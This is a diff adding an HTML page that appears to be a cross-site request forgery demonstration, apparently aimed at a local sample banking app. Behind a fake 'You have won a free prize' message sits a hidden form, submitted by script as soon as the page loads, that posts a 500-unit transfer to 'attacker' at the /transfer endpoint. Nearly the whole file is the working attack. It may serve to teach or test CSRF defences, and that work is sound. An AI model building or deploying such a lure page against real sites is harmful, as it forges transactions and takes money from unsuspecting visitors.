@@ -1,0 +1,31 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Win a Free Prize!</title>
+  <style>
+    body{font-family:system-ui,Arial,sans-serif;max-width:560px;margin:40px auto;text-align:center}
+    .box{border:1px solid #ddd;border-radius:10px;padding:30px}
+    h1{color:#c026d3}
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h1>🎉 Congratulations! 🎉</h1>
+    <p>You have won a free prize. Please wait while we load your reward...</p>
+    <p><small>(This harmless-looking page is actually forging a bank transfer.)</small></p>
+  </div>
+
+  <!-- The malicious hidden form. It targets the victim bank's /transfer
+       endpoint. It auto-submits on page load. The victim never clicks. -->
+  <form id="csrf" action="http://localhost:3000/transfer" method="POST" style="display:none">
+    <input name="to" value="attacker">
+    <input name="amount" value="500">
+  </form>
+
+  <script>
+    // Auto-submit as soon as the page loads.
+    document.getElementById('csrf').submit();
+  </script>
+</body>
+</html>
